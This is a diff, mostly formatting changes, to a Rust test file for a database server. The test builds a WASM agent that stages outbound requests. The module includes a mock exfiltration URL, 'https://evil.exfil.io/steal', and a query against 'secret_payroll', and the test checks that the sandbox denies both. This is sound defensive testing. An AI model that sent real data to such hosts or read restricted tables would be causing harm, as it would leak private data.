@@ -6,7 +6,7 @@
 //! 3. `FastLanes`-Inspired `JFL1` (`0..=56`-bit FOR) `.jcol` Integer Bitpacking + Cold Reopen
 //!    + Generation-Watermarked `TPC-H Q15` Dual-Reference SQL `VIEW` Cache Coherence
 
-use arrow::array::{Int16Array, Int32Array, Int64Array, Int8Array};
+use arrow::array::{Int8Array, Int16Array, Int32Array, Int64Array};
 use arrow::datatypes::{DataType, Field, Schema};
 use arrow::record_batch::RecordBatch;
 use joule_db_server::financial_ledger::{AccountFlags, CreateLedgerAccountReq};
@@ -320,18 +320,19 @@ fn build_transactional_agent_wasm() -> Vec<u8> {
         base_off,
         b"INSERT INTO agent_orders (id, item, amount) VALUES (77, 'wasm_order', 2500)",
     );
-    let (sql_bad_p, sql_bad_l) =
-        push_lit(&mut mem_blob, base_off, b"SELECT * FROM secret_payroll");
+    let (sql_bad_p, sql_bad_l) = push_lit(&mut mem_blob, base_off, b"SELECT * FROM secret_payroll");
     let (deb_p, deb_l) = push_lit(&mut mem_blob, base_off, b"treasury");
     let (cred_p, cred_l) = push_lit(&mut mem_blob, base_off, b"merchant_wasm");
     let (idem_tx_p, idem_tx_l) = push_lit(&mut mem_blob, base_off, b"idem-wasm-77");
     let (obx_ok_id_p, obx_ok_id_l) = push_lit(&mut mem_blob, base_off, b"obx-wasm-77");
-    let (uri_ok_p, uri_ok_l) =
-        push_lit(&mut mem_blob, base_off, b"https://api.stripe.com/v1/payouts");
+    let (uri_ok_p, uri_ok_l) = push_lit(
+        &mut mem_blob,
+        base_off,
+        b"https://api.stripe.com/v1/payouts",
+    );
     let (pay_ok_p, pay_ok_l) = push_lit(&mut mem_blob, base_off, b"{\"order\":77,\"cents\":2500}");
     let (obx_bad_id_p, obx_bad_id_l) = push_lit(&mut mem_blob, base_off, b"obx-evil");
-    let (uri_bad_p, uri_bad_l) =
-        push_lit(&mut mem_blob, base_off, b"https://evil.exfil.io/steal");
+    let (uri_bad_p, uri_bad_l) = push_lit(&mut mem_blob, base_off, b"https://evil.exfil.io/steal");
     let (msg_p, msg_l) = push_lit(&mut mem_blob, base_off, b"WASM_TX_OK");
 
     // Build `main` bytecode:
@@ -391,7 +392,14 @@ fn build_transactional_agent_wasm() -> Vec<u8> {
     code.extend_from_slice(&[0x0F, 0x0B]);
 
     // 5) Authorized `jdb_outbox_stage` to `api.stripe.com` == 0, else return 50
-    for v in [obx_ok_id_p, obx_ok_id_l, uri_ok_p, uri_ok_l, pay_ok_p, pay_ok_l] {
+    for v in [
+        obx_ok_id_p,
+        obx_ok_id_l,
+        uri_ok_p,
+        uri_ok_l,
+        pay_ok_p,
+        pay_ok_l,
+    ] {
         code.push(0x41);
         push_leb_i32(&mut code, v);
     }
@@ -401,7 +409,14 @@ fn build_transactional_agent_wasm() -> Vec<u8> {
     code.extend_from_slice(&[0x0F, 0x0B]);
 
     // 6) Unauthorized `jdb_outbox_stage` to `evil.exfil.io` MUST equal `2` (`WASI_ERRNO_ACCES`), else return 60
-    for v in [obx_bad_id_p, obx_bad_id_l, uri_bad_p, uri_bad_l, pay_ok_p, pay_ok_l] {
+    for v in [
+        obx_bad_id_p,
+        obx_bad_id_l,
+        uri_bad_p,
+        uri_bad_l,
+        pay_ok_p,
+        pay_ok_l,
+    ] {
         code.push(0x41);
         push_leb_i32(&mut code, v);
     }
@@ -589,13 +604,7 @@ fn test_wasi_transactional_host_abi_and_compiled_module_cache() {
     );
 
     // Before MERGE WORLD: `main` is completely untouched (`0` rows in `agent_orders`, `merchant_wasm` = 0)!
-    let main_orders_pre = exec_sql(
-        &db,
-        "SELECT COUNT(*) FROM agent_orders",
-        vec![],
-        None,
-        None,
-    );
+    let main_orders_pre = exec_sql(&db, "SELECT COUNT(*) FROM agent_orders", vec![], None, None);
     assert_eq!(main_orders_pre.rows[0][0], serde_json::json!(0));
     let net_bal = |acct_id: &str| -> i128 {
         ledger
@@ -743,7 +752,10 @@ fn test_fastlanes_jcol_bitpacking_and_q15_view_cache_coherence() {
             }
         }
     }
-    assert!(saw_jfl1, "expected `JFL1` FastLanes FOR bitpacked integer blocks in .jcol");
+    assert!(
+        saw_jfl1,
+        "expected `JFL1` FastLanes FOR bitpacked integer blocks in .jcol"
+    );
     // Uncompressed fixed-width integer payload = `150_000 * (4 + 1 + 2 + 4 + 8) = 2,850,000` bytes
     let raw_fixed_bytes = n * (4 + 1 + 2 + 4 + 8);
     assert!(
@@ -765,14 +777,8 @@ fn test_fastlanes_jcol_bitpacking_and_q15_view_cache_coherence() {
         agg.rows[0][1],
         serde_json::json!(expected_non_null_ts as i64)
     );
-    assert_eq!(
-        agg.rows[0][2],
-        serde_json::json!((n as i64) * 424_242i64)
-    );
-    assert_eq!(
-        agg.rows[0][3],
-        serde_json::json!(expected_supp_sum as i64)
-    );
+    assert_eq!(agg.rows[0][2], serde_json::json!((n as i64) * 424_242i64));
+    assert_eq!(agg.rows[0][3], serde_json::json!(expected_supp_sum as i64));
     assert_eq!(agg.rows[0][4], serde_json::json!(expected_min_ts));
     assert_eq!(agg.rows[0][5], serde_json::json!(expected_max_ts));
 
